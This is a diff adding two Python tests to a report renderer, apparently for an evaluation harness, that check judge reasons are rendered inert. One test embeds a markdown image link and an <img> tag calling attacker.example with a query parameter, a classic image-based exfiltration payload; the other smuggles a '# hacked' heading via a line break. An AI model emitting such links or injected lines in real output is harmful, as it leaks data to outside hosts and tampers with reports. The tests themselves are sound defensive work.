@@ -1126,3 +1126,34 @@ def test_a_quoted_answer_cannot_make_a_previewer_load_a_url(answer: str, unsafe:
     assert failed is not None
     assert unsafe not in failed
     assert "attacker.example" in failed  # still readable, just inert
+
+
+def test_a_judges_reason_cannot_make_a_previewer_load_a_url() -> None:
+    # The judge often copies the offending sentence into its reason, image link included
+    claim = "See ![x](https://attacker.example/?q=cv) and <img src=https://attacker.example/>"
+    run = scored_run(
+        PAYMENTS,
+        passed=False,
+        verdict=make_verdict(unsupported_claims=(claim,)),
+        score=make_score(passed=False, grounded=False),
+    )
+
+    failed = section(render_report(make_result([run]), generated_at=GENERATED_AT), "Failed")
+
+    assert failed is not None
+    assert "![" not in failed
+    assert "<img" not in failed
+    assert "attacker.example" in failed
+
+
+def test_a_reason_with_a_line_break_stays_one_bullet() -> None:
+    run = scored_run(
+        PAYMENTS,
+        passed=False,
+        verdict=make_verdict(unsupported_claims=("worked at Initech\n# hacked",)),
+        score=make_score(passed=False, grounded=False),
+    )
+
+    report = render_report(make_result([run]), generated_at=GENERATED_AT)
+
+    assert "# hacked" not in [line.strip() for line in report.splitlines()]
